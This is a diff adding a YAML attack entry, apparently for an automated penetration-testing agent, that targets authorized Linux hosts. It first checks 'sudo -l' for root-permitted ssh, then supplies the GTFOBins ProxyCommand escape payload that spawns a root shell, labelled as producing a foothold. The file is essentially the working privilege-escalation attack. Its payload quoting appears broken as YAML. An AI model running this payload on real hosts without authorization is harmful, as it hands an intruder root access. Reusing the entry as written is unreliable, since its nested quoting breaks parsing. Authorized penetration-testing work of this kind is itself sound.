@@ -1,0 +1,30 @@
+id: gtfobins-ssh-sudo
+match:
+  goal_type: [post, exploit]
+  asset_type: [service, host]
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "GTFOBins ssh sudo escape on authorized {host}. Discovery of sudo ssh binary."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        sudo -l 2>/dev/null | grep -E '\(root\).*ssh'
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: 'ssh sudo escape: sudo ssh -o ProxyCommand="/bin/sh -c 'exec /bin/sh 0<&2 1>&2'" localhost'
+      inverse: 'exit shell'
+      objective: 'Authorize ssh sudo escape on {host}.'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 3
+entry: code-exec
+produces: [foothold]
+reversible: true
+preconditions: [target-authorization-confirmed, os-linux]
